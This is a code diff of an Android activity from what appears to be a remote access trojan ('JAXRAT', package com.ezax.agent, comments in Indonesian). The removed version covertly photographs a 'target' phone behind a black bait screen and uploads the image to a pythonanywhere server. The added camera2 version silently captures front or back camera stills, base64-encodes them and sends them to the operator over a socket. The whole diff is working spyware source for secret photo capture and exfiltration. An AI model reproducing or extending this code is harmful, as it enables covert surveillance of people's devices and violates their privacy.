@@ -2,113 +2,197 @@ package com.ezax.agent;
 
 import android.Manifest;
 import android.app.Activity;
+import android.content.Context;
 import android.content.pm.PackageManager;
-import android.hardware.Camera;
+import android.graphics.ImageFormat;
+import android.hardware.camera2.CameraAccessException;
+import android.hardware.camera2.CameraCaptureSession;
+import android.hardware.camera2.CameraCharacteristics;
+import android.hardware.camera2.CameraDevice;
+import android.hardware.camera2.CameraManager;
+import android.hardware.camera2.CaptureRequest;
+import android.media.Image;
+import android.media.ImageReader;
 import android.os.Bundle;
 import android.os.Handler;
-import android.os.Looper;
+import android.os.HandlerThread;
+import android.util.Base64;
 import android.util.Log;
 import android.view.Surface;
-import android.view.SurfaceHolder;
-import android.view.SurfaceView;
-import android.widget.FrameLayout;
+import androidx.annotation.NonNull;
 import androidx.core.app.ActivityCompat;
-import java.io.*;
-import java.net.HttpURLConnection;
-import java.net.URL;
+import androidx.core.content.ContextCompat;
+import org.json.JSONObject;
+import java.nio.ByteBuffer;
+import java.util.Arrays;
 
 public class CameraActivity extends Activity {
-    private Camera camera;
-    private int cameraId = 0;
+    private static final String TAG = "JXR_CAM";
+    private static final int PERMISSION_REQUEST_CODE = 200;
+
+    private CameraManager manager;
+    private String cameraId;
+    private CameraDevice cameraDevice;
+    private CameraCaptureSession captureSession;
+    private ImageReader imageReader;
+    private Handler backgroundHandler;
+    private HandlerThread backgroundThread;
     private boolean isFront = false;
-    private String serverUrl = "https://ezax.pythonanywhere.com/api/upload_image/hp_target_1"; // PASTIKAN IP INI SESUAI
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
-
-        if (ActivityCompat.checkSelfPermission(this, Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
-            finish(); return;
-        }
-
         isFront = getIntent().getBooleanExtra("FRONT", false);
 
-        // Bikin layar hitam (SurfaceView) sebagai pancingan
-        FrameLayout layout = new FrameLayout(this);
-        SurfaceView surfaceView = new SurfaceView(this);
-        layout.addView(surfaceView);
-        setContentView(layout);
+        backgroundThread = new HandlerThread("CameraBackground");
+        backgroundThread.start();
+        backgroundHandler = new Handler(backgroundThread.getLooper());
 
-        surfaceView.getHolder().addCallback(new SurfaceHolder.Callback() {
-            @Override
-            public void surfaceCreated(SurfaceHolder holder) {
-                try {
-                    Camera.CameraInfo cameraInfo = new Camera.CameraInfo();
-                    for (int camIdx = 0; camIdx < Camera.getNumberOfCameras(); camIdx++) {
-                        Camera.getCameraInfo(camIdx, cameraInfo);
-                        if (isFront && cameraInfo.facing == Camera.CameraInfo.CAMERA_FACING_FRONT) {
-                            cameraId = camIdx; break;
-                        } else if (!isFront && cameraInfo.facing == Camera.CameraInfo.CAMERA_FACING_BACK) {
-                            cameraId = camIdx; break;
-                        }
-                    }
+        manager = (CameraManager) getSystemService(Context.CAMERA_SERVICE);
 
-                    camera = Camera.open(cameraId);
-                    camera.setPreviewDisplay(holder);
-                    camera.startPreview();
-
-                    // Otomatis jepret setelah 1.5 detik
-                    new Handler(Looper.getMainLooper()).postDelayed(() -> {
-                        try {
-                            camera.takePicture(null, null, (data, cam) -> {
-                                uploadImage(data);
-                            });
-                        } catch (Exception e) {
-                            Log.e("JAXRAT", "Gagal jepret otomatis", e);
-                            finish();
-                        }
-                    }, 1500);
-
-                } catch (Exception e) {
-                    Log.e("JAXRAT", "Kamera gagal dibuka", e);
-                    finish();
-                }
-            }
-            @Override public void surfaceChanged(SurfaceHolder holder, int format, int width, int height) {}
-            @Override public void surfaceDestroyed(SurfaceHolder holder) {}
-        });
+        // Cek izin runtime dulu
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
+            ActivityCompat.requestPermissions(this, new String[]{Manifest.permission.CAMERA}, PERMISSION_REQUEST_CODE);
+        } else {
+            setupCamera();
+        }
     }
 
-    private void uploadImage(byte[] imageBytes) {
-        new Thread(() -> {
-            try {
-                URL url = new URL(serverUrl);
-                HttpURLConnection conn = (HttpURLConnection) url.openConnection();
-                conn.setDoOutput(true);
-                conn.setRequestMethod("POST");
-                String boundary = "***";
-                conn.setRequestProperty("Content-Type", "multipart/form-data;boundary=" + boundary);
+    @Override
+    public void onRequestPermissionsResult(int requestCode, @NonNull String[] permissions, @NonNull int[] grantResults) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
+        if (requestCode == PERMISSION_REQUEST_CODE) {
+            if (grantResults.length > 0 && grantResults[0] == PackageManager.PERMISSION_GRANTED) {
+                setupCamera();
+            } else {
+                Log.e(TAG, "Izin kamera ditolak user");
+                finish();
+            }
+        }
+    }
 
-                DataOutputStream request = new DataOutputStream(conn.getOutputStream());
-                request.writeBytes("--" + boundary + "\r\n");
-                request.writeBytes("Content-Disposition: form-data; name=\"image\";filename=\"image.jpg\"\r\n\r\n");
-                request.write(imageBytes);
-                request.writeBytes("\r\n--" + boundary + "--\r\n");
-                request.flush(); request.close();
-                conn.getResponseCode();
-            } catch (Exception e) { }
+    private void setupCamera() {
+        try {
+            for (String id : manager.getCameraIdList()) {
+                CameraCharacteristics chars = manager.getCameraCharacteristics(id);
+                Integer facing = chars.get(CameraCharacteristics.LENS_FACING);
+                if (facing != null && ((isFront && facing == CameraCharacteristics.LENS_FACING_FRONT) || 
+                    (!isFront && facing == CameraCharacteristics.LENS_FACING_BACK))) {
+                    cameraId = id; break;
+                }
+            }
+            if (cameraId != null) {
+                takePicture();
+            } else {
+                Log.e(TAG, "Kamera tidak ditemukan (depan/belakang)");
+                finish();
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "Gagal setup kamera", e);
+            finish();
+        }
+    }
+
+    private void takePicture() {
+        try {
+            if (ActivityCompat.checkSelfPermission(this, Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
+                finish(); return;
+            }
             
-            // Tutup Activity setelah upload
-            runOnUiThread(this::finish); 
-        }).start();
+            // Resolusi kecil dulu biar cepet dan gak memberatkan payload base64
+            imageReader = ImageReader.newInstance(640, 480, ImageFormat.JPEG, 1);
+            
+            imageReader.setOnImageAvailableListener(reader -> {
+                Image image = reader.acquireLatestImage();
+                if (image != null) {
+                    ByteBuffer buffer = image.getPlanes()[0].getBuffer();
+                    byte[] bytes = new byte[buffer.remaining()];
+                    buffer.get(bytes);
+                    image.close();
+                    
+                    String encoded = Base64.encodeToString(bytes, Base64.NO_WRAP);
+                    try {
+                        JSONObject data = new JSONObject();
+                        data.put("base64", encoded);
+                        data.put("posisi", isFront ? "depan" : "belakang");
+                        SocketManager.emitFoto(data);
+                    } catch (Exception e) { Log.e(TAG, "Gagal emit foto", e); }
+                    
+                    closeCamera();
+                    finish();
+                }
+            }, backgroundHandler);
+
+            manager.openCamera(cameraId, new CameraDevice.StateCallback() {
+                @Override
+                public void onOpened(@NonNull CameraDevice camera) {
+                    cameraDevice = camera;
+                    try {
+                        Surface surface = imageReader.getSurface();
+                        CaptureRequest.Builder builder = cameraDevice.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE);
+                        builder.addTarget(surface);
+                        
+                        // Tambah Autofocus biar gambar gak blur
+                        builder.set(CaptureRequest.CONTROL_AF_MODE, CaptureRequest.CONTROL_AF_MODE_CONTINUOUS_PICTURE);
+                        
+                        cameraDevice.createCaptureSession(Arrays.asList(surface), new CameraCaptureSession.StateCallback() {
+                            @Override
+                            public void onConfigured(@NonNull CameraCaptureSession session) {
+                                captureSession = session;
+                                try {
+                                    captureSession.capture(builder.build(), null, backgroundHandler);
+                                } catch (Exception e) { 
+                                    Log.e(TAG, "Gagal capture", e);
+                                    closeCamera(); finish(); 
+                                }
+                            }
+                            @Override
+                            public void onConfigureFailed(@NonNull CameraCaptureSession session) { 
+                                Log.e(TAG, "Config session gagal");
+                                closeCamera(); finish(); 
+                            }
+                        }, backgroundHandler);
+                    } catch (Exception e) { 
+                        Log.e(TAG, "Gagal buat session", e);
+                        closeCamera(); finish(); 
+                    }
+                }
+                @Override
+                public void onDisconnected(@NonNull CameraDevice camera) { 
+                    camera.close(); 
+                }
+                @Override
+                public void onError(@NonNull CameraDevice camera, int error) { 
+                    Log.e(TAG, "Camera error: " + error);
+                    camera.close(); finish(); 
+                }
+            }, backgroundHandler);
+            
+        } catch (Exception e) { 
+            Log.e(TAG, "Gagal ambil foto", e); 
+            closeCamera(); finish(); 
+        }
+    }
+
+    private void closeCamera() {
+        if (captureSession != null) {
+            captureSession.close();
+            captureSession = null;
+        }
+        if (cameraDevice != null) {
+            cameraDevice.close();
+            cameraDevice = null;
+        }
+        if (imageReader != null) {
+            imageReader.close();
+            imageReader = null;
+        }
     }
 
     @Override
     protected void onDestroy() {
+        closeCamera();
+        if (backgroundThread != null) backgroundThread.quitSafely();
         super.onDestroy();
-        if (camera != null) {
-            try { camera.stopPreview(); camera.release(); } catch (Exception e) {}
-            camera = null;
-        }
     }
 }
